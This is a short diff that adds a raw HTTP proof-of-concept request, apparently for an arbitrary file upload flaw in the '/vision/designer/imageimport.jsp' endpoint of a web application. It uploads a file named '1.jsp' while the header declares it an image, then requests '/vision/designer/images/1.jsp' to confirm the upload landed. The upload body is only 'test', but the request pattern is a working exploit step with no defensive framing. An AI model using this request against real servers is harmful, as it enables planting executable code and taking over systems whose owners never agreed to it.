@@ -1,0 +1,13 @@
+POST /vision/designer/imageimport.jsp HTTP/1.1
+Host: 
+Cookie: UserLogging=false; FQConfigLogined=; FQPassword=; JSESSIONID=AAEDEBC8984E4F540DFAAF8C0F932035
+X-File-Type: image
+X-File-Name: 1.jsp
+Connection: close
+Upgrade-Insecure-Requests: 1
+Content-Type: multipart/form-data; boundary=---------------------------2927288396864
+
+test
+
+
+GET /vision/designer/images/1.jsp
